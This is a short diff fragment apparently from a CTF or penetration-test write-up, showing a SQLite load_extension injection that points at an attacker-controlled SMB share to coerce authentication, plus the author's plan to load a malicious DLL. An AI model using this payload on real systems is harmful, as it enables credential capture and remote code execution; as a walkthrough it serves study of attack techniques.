@@ -251,4 +251,5 @@ SELECT load_extension('\\10.10.14.183\test','DllMain');
 
 So i coerced auth to my machine and it shows the app is running as `web` but this hash also does not crack!
 
-But this also tells me that `load_extension` is allowe
+But this also tells me that `load_extension` is allowed here, i can use this and pull from a malicious DLL
+
